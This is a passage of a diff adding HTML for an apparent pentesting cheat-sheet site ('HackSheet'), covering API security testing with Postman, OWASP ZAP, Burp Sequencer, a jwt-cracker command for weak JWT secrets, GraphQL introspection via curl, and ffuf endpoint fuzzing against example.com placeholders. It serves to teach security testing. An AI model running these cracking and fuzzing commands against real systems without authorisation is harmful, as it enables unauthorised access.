+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>otool -L /path/to/binary</code></pre>
+                            <p>Lists shared libraries used by an iOS binary.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/KJCracks/Clutch" target="_blank">Clutch GitHub <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://www.owasp.org/index.php/OWASP_Mobile_Security_Testing_Guide" target="_blank">OWASP Mobile Testing Guide <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+            </section>
+
+            <section id="api" class="section">
+                <h2>API Testing</h2>
+                <p>Tools and techniques for API security testing.</p>
+                
+                <div class="tool-card">
+                    <h3>Postman</h3>
+                    <p>Popular API client for testing and development.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Basic Authentication</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>// In Authorization tab
+Type: Basic Auth
+Username: user
+Password: pass</code></pre>
+                            <p>Sets up Basic Authentication for API requests.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>JWT Authentication</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>// In Authorization tab
+Type: Bearer Token
+Token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...</code></pre>
+                            <p>Sets up JWT Bearer token authentication.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Test Script Example</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>// In Tests tab
+pm.test("Status code is 200", function () {
+    pm.response.to.have.status(200);
+});
+
+pm.test("Response contains auth token", function () {
+    var jsonData = pm.response.json();
+    pm.expect(jsonData.token).to.exist;
+});</code></pre>
+                            <p>Tests for successful response and presence of auth token.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://www.postman.com/" target="_blank">Official Website <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://learning.postman.com/docs/getting-started/introduction/" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>OWASP ZAP API Scan</h3>
+                    <p>API-specific scanning using OWASP ZAP.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>API Scan with OpenAPI Spec</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>zap-api-scan.py -t https://api.example.com -f openapi -d -r report.html</code></pre>
+                            <p>Scans an API using its OpenAPI specification.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>API Scan with Authentication</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>zap-api-scan.py -t https://api.example.com -f openapi -d -c config.conf -r report.html</code></pre>
+                            <p>Scans an API with custom authentication configuration.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://www.zaproxy.org/docs/docker/api-scan/" target="_blank">ZAP API Scan Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Burp Suite for API Testing</h3>
+                    <p>Using Burp Suite specifically for API security testing.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Import OpenAPI/Swagger</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>// In Burp Suite Professional
+1. Go to Target tab
+2. Right-click on site
+3. Select "Engagement tools" > "Import OpenAPI definition"</code></pre>
+                            <p>Imports API definition for automated scanning.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>API Sequence Attack</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>// In Burp Suite Professional
+1. Capture API requests in sequence
+2. Right-click and select "Send to Sequencer"
+3. Analyze token randomness and patterns</code></pre>
+                            <p>Tests for API sequence and token generation vulnerabilities.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://portswigger.net/burp/documentation/desktop/tools/sequencer" target="_blank">Burp Sequencer Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>API Security Command Line Tools</h3>
+                    <p>Various CLI tools for API security testing.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>JWT Token Analysis</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>jwt-cracker eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9... -a HS256</code></pre>
+                            <p>Attempts to crack a JWT token with a weak secret.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>GraphQL Introspection</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>curl -X POST -H "Content-Type: application/json" \
+--data '{"query":"{ __schema { queryType { name } } }"}' \
+https://api.example.com/graphql</code></pre>
+                            <p>Tests if GraphQL introspection is enabled, which could leak API schema information.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>API Fuzzing with FFuF</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>ffuf -w wordlist.txt -u https://api.example.com/FUZZ \
+-H "Authorization: Bearer token"</code></pre>
+                            <p>Fuzzes API endpoints to discover hidden or undocumented endpoints.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/ticarpi/jwt_tool" target="_blank">JWT Tool GitHub <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://github.com/ffuf/ffuf" target="_blank">FFuF GitHub <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+            </section>
+        </main>
+    </div>
+
+    <footer>
+        <p>&copy; 2025 HackSheet – All-in-One Pentesting Reference</p>
+        <p>For educational purposes only. Use responsibly and ethically.</p>
+        <p class="backend-placeholder">Future backend integration: <span class="highlight">Python (Flask)</span> or <span class="highlight">Java (Spring Boot)</span> for advanced search and export features.</p>
+    </footer>
+
+    <script src="script.js"></script>
+</body>
+</html>
